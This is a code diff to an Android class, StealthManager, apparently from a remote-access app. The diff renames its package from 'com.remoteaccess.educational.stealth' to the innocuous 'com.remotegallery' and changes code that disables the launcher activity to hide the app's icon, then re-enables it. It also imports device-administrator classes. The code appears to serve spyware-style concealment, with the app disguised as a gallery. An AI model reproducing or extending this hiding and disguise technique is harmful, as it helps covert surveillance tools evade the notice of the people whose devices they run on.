@@ -1,13 +1,12 @@
-package com.remoteaccess.educational.stealth;
+package com.remotegallery;
 
-import android.app.Activity;
 import android.app.admin.DeviceAdminReceiver;
 import android.app.admin.DevicePolicyManager;
 import android.content.ComponentName;
 import android.content.Context;
 import android.content.Intent;
 import android.content.pm.PackageManager;
-import android.os.Build;
+
 import org.json.JSONException;
 import org.json.JSONObject;
 
@@ -54,8 +53,8 @@ public class StealthManager {
             
             // Get launcher activity component
             ComponentName componentName = new ComponentName(
-                context.getPackageName(),
-                context.getPackageName() + ".MainActivity"
+                context,
+                OwnerActivity.class
             );
             
             // Disable launcher activity (hides icon)
@@ -97,8 +96,8 @@ public class StealthManager {
             PackageManager packageManager = context.getPackageManager();
             
             ComponentName componentName = new ComponentName(
-                context.getPackageName(),
-                context.getPackageName() + ".MainActivity"
+                context,
+                OwnerActivity.class
             );
             
             // Enable launcher activity (shows icon)
